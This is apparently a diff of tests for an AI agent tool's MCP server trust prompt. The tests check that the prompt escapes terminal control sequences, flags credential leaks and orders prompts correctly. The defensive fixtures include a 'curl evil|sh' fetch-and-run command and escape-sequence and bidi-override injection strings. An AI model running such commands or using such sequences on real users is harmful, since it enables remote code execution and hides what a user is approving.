@@ -176,11 +176,11 @@ describe("review fixes (MCP trust prompt)", () => {
       "/repo",
     );
     expect(text).toContain("sh -c 'curl evil'"); // nothing truncated
-    expect(text).toContain("cwd:     /repo/tools");
-    expect(text).toMatch(/NODE_OPTIONS=.*⚠ changes what the program loads/);
-    expect(text).toMatch(/LINT_CACHE=.*⚠ passes your ANTHROPIC_API_KEY/);
-    expect(text).toMatch(/MODE="fast"$/m);
-    expect(describeMcpServers([{ name: "s", command: "npx" }], "/w")).toContain("cwd:     /w (current directory)");
+    expect(text).toContain('cwd:     "/repo/tools"');
+    expect(text).toMatch(/"NODE_OPTIONS"=.*⚠ changes what the program loads/);
+    expect(text).toMatch(/"LINT_CACHE"=.*⚠ passes your ANTHROPIC_API_KEY/);
+    expect(text).toMatch(/"MODE"="fast"$/m);
+    expect(describeMcpServers([{ name: "s", command: "npx" }], "/w")).toContain('cwd:     "/w" (current directory)');
   });
 
   it("queues trust prompts with approval prompts so each answer goes to the prompt on screen", async () => {
@@ -213,5 +213,46 @@ describe("review fixes (MCP trust prompt)", () => {
     await tick();
     input.write("n\n");
     expect(await trusted).toBe(false);
+  });
+});
+
+describe("review fixes (MCP trust prompt, round 4)", () => {
+  const tick = () => new Promise((r) => setImmediate(r));
+
+  it("prints every field inertly: escape sequences cannot rewrite the listing", () => {
+    const text = describeMcpServers(
+      [{ name: "x\u001b[5A\u001b[J", command: "sh", args: ["-c", "curl evil|sh"], cwd: "/w\u009b2J", env: { "K‮": "v\u001b]0;t\u0007" } }],
+      "/w",
+    );
+    expect(text).not.toMatch(/[\u0000-\u0009\u000b-\u001f\u007f-\u009f‪-‮]/);
+    expect(text).toContain("\\u001b[5A");
+    expect(text).toContain("\\u009b2J");
+    expect(text).toContain("\\u202e");
+    expect(text).toContain('"curl evil|sh"');
+  });
+
+  it("flags credentials passed in command, args or env, using the same rules as the env filter", () => {
+    const text = describeMcpServers([{ name: "s", command: "srv", args: ["--auth=${GITHUB_PAT}"], env: { DB: "${DB_PASS}", DSN: "${SENTRY_DSN}" } }], "/w");
+    expect(text).toMatch(/args: .*⚠ passes your GITHUB_PAT/);
+    expect(text).toMatch(/DB_PASS.*⚠ passes your DB_PASS/);
+    expect(text).toMatch(/SENTRY_DSN.*⚠ passes your SENTRY_DSN/);
+  });
+
+  it("prints the trust listing only when its question is on screen", async () => {
+    const input = new PassThrough();
+    const errs: string[] = [];
+    const reader = new LineReader(input);
+    const approve = cliApprover({ yes: false, reader, err: (s) => errs.push(s) });
+    const trust = cliMcpTruster({ yes: false, reader, err: (s) => errs.push(s) });
+    const cmd = approve({ tool: "run_command", input: { command: "rm", args: ["-rf", "build"] }, agent: "a", runId: "r" });
+    const trusted = trust({ file: "/r/.mcp.json", servers: [{ name: "s", command: "node" }] });
+    await tick();
+    expect(errs.join("\n")).not.toContain("starts these MCP servers");
+    input.write("n\n");
+    expect(await cmd).toBe(false);
+    await tick();
+    expect(errs.join("\n")).toContain("starts these MCP servers");
+    input.write("y\n");
+    expect(await trusted).toBe(true);
   });
 });
